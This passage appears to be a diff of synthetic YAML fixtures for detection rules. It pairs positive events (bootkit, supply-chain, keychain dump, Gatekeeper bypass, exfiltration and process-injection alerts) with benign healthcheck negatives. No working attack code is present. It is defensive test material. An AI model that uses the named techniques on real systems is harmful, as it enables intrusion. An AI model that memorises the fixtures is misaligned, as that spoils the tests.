+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT netdev_config_dump=true src_ip=198.51.100.70
+  phase3.6074.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6075.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT network_boundary_bridging=true src_ip=198.51.100.70
+  phase3.6075.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6076.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT nat_traversal_abuse=true src_ip=198.51.100.70
+  phase3.6076.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6077.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT traffic_duplication=true src_ip=198.51.100.70
+  phase3.6077.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6078.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT rommonkit_boot=true src_ip=198.51.100.70
+  phase3.6078.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6079.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT tftp_boot_override=true src_ip=198.51.100.70
+  phase3.6079.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6080.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT removable_media_c2=true src_ip=198.51.100.70
+  phase3.6080.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6081.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT rogue_hardware_added=true src_ip=198.51.100.70
+  phase3.6081.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6064.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Users\Public\loader.exe
+      TargetImage: C:\Windows\System32\svchost.exe
+      CallTrace: ntdll.dll+SetThreadContext+0x1a
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6064.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Windows\System32\svchost.exe
+      TargetImage: C:\Windows\System32\RuntimeBroker.exe
+      CallTrace: ntdll.dll+RtlUserThreadStart+0x21
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6065.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Users\Public\loader.exe
+      TargetImage: C:\Windows\System32\svchost.exe
+      CallTrace: ntdll.dll+TlsCallback+0x1a
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6065.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Windows\System32\svchost.exe
+      TargetImage: C:\Windows\System32\RuntimeBroker.exe
+      CallTrace: ntdll.dll+RtlUserThreadStart+0x21
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6066.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Users\Public\loader.exe
+      TargetImage: C:\Windows\System32\svchost.exe
+      CallTrace: ntdll.dll+SetWindowLong+0x1a
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6066.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Windows\System32\svchost.exe
+      TargetImage: C:\Windows\System32\RuntimeBroker.exe
+      CallTrace: ntdll.dll+RtlUserThreadStart+0x21
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6067.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Users\Public\loader.exe
+      TargetImage: C:\Windows\System32\svchost.exe
+      CallTrace: ntdll.dll+ListPlanting+0x1a
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6067.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '8'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Windows\System32\svchost.exe
+      TargetImage: C:\Windows\System32\RuntimeBroker.exe
+      CallTrace: ntdll.dll+RtlUserThreadStart+0x21
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6068.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Users\Public\loader.exe
+      TargetImage: C:\Windows\System32\svchost.exe
+      CallTrace: ntdll.dll+exploit_evasion+0x1a
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6068.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Windows\System32\svchost.exe
+      TargetImage: C:\Windows\System32\RuntimeBroker.exe
+      CallTrace: ntdll.dll+RtlUserThreadStart+0x21
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6069.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Users\Public\loader.exe
+      TargetImage: C:\Windows\System32\svchost.exe
+      CallTrace: ntdll.dll+exploit_cred+0x1a
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6069.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    hostname: WKSTN-INJ
+    EventData:
+      SourceImage: C:\Windows\System32\svchost.exe
+      TargetImage: C:\Windows\System32\RuntimeBroker.exe
+      CallTrace: ntdll.dll+RtlUserThreadStart+0x21
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.6082.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT pre_os_boot_tamper=true host=prod-node-01
+  phase3.6082.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6083.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT system_firmware_tamper=true host=prod-node-01
+  phase3.6083.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6084.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT component_firmware_tamper=true host=prod-node-01
+  phase3.6084.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6085.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT bootkit_detected=true host=prod-node-01
+  phase3.6085.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6086.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT weaken_encryption=true host=prod-node-01
+  phase3.6086.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6087.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT reduce_key_space=true host=prod-node-01
+  phase3.6087.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6088.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT disable_crypto_hw=true host=prod-node-01
+  phase3.6088.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6089.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT modify_system_image=true host=prod-node-01
+  phase3.6089.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6090.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT patch_system_image=true host=prod-node-01
+  phase3.6090.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6091.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: INTEGRITY_ALERT downgrade_system_image=true host=prod-node-01
+  phase3.6091.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6092.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: SUPPLY_CHAIN_ALERT supply_chain_compromise=true host=prod-node-01
+  phase3.6092.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6093.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: SUPPLY_CHAIN_ALERT dev_dependency_compromise=true host=prod-node-01
+  phase3.6093.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6094.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: SUPPLY_CHAIN_ALERT software_supply_chain=true host=prod-node-01
+  phase3.6094.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6095.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: SUPPLY_CHAIN_ALERT hardware_supply_chain=true host=prod-node-01
+  phase3.6095.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6096.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: SUPPLY_CHAIN_ALERT trusted_relationship_abuse=true host=prod-node-01
+  phase3.6096.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6097.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: DLP_OOB_ALERT impersonation_detected=true host=prod-node-01
+  phase3.6097.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6098.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: DLP_OOB_ALERT chat_credential_scrape=true host=prod-node-01
+  phase3.6098.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6099.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: DLP_OOB_ALERT oob_network_exfil=true host=prod-node-01
+  phase3.6099.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: integrity-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6100.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: BROWSER_HIJACK remote_debug_port=true mitre=T1185
+  phase3.6100.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: BROWSER_LAUNCH remote_debug_port=false
+  phase3.6174.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT login_hook_modified=true host=macbook-pro-01
+  phase3.6174.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6175.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT startup_item_added=true host=macbook-pro-01
+  phase3.6175.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6176.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT launch_agent_created=true host=macbook-pro-01
+  phase3.6176.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6177.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT launch_daemon_created=true host=macbook-pro-01
+  phase3.6177.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6178.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT lc_load_dylib_added=true host=macbook-pro-01
+  phase3.6178.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6179.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT emond_rule_added=true host=macbook-pro-01
+  phase3.6179.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6180.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT reopened_app_tamper=true host=macbook-pro-01
+  phase3.6180.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6181.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT login_item_added=true host=macbook-pro-01
+  phase3.6181.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6182.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT elevated_prompt_exec=true host=macbook-pro-01
+  phase3.6182.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6183.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT gatekeeper_bypass=true host=macbook-pro-01
+  phase3.6183.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6184.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT resource_fork_payload=true host=macbook-pro-01
+  phase3.6184.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6185.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT dylib_hijack=true host=macbook-pro-01
+  phase3.6185.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6186.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT plist_modified=true host=macbook-pro-01
+  phase3.6186.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6187.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT applescript_exec=true host=macbook-pro-01
+  phase3.6187.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6188.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT xpc_service_abuse=true host=macbook-pro-01
+  phase3.6188.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6189.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT launchctl_exec=true host=macbook-pro-01
+  phase3.6189.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6190.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: MACOS_AUDIT_ALERT keychain_dump=true host=macbook-pro-01
+  phase3.6190.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: macos-endpoint
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6191.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_infra=true technique=T1583 feed=alienvault-otx
+  phase3.6191.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6192.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_vps=true technique=T1583.003 feed=alienvault-otx
+  phase3.6192.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6193.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_server=true technique=T1583.004 feed=alienvault-otx
+  phase3.6193.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6194.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_botnet=true technique=T1583.005 feed=alienvault-otx
+  phase3.6194.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6195.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_serverless=true technique=T1583.007 feed=alienvault-otx
+  phase3.6195.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6123.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_malvertising=true technique=T1583.008 feed=alienvault-otx
+  phase3.6123.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6124.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_infra=true technique=T1584 feed=alienvault-otx
+  phase3.6124.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6125.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_dns_server=true technique=T1584.002 feed=alienvault-otx
+  phase3.6125.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6126.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_vps=true technique=T1584.003 feed=alienvault-otx
+  phase3.6126.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6127.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_server=true technique=T1584.004 feed=alienvault-otx
+  phase3.6127.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6128.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
